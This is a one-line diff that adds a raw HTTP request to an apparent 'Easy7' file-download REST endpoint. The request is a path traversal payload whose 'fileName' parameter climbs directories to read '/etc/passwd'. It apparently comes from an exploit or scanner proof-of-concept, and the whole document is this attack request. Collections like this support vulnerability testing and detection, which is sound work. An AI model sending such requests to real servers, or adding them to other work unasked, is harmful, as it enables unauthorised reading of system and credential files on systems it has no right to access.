@@ -1,0 +1,1 @@
+GET /Easy7/rest/file/downloadFile?fileName=/../../../../../../../../etc/passwd HTTP/1.1
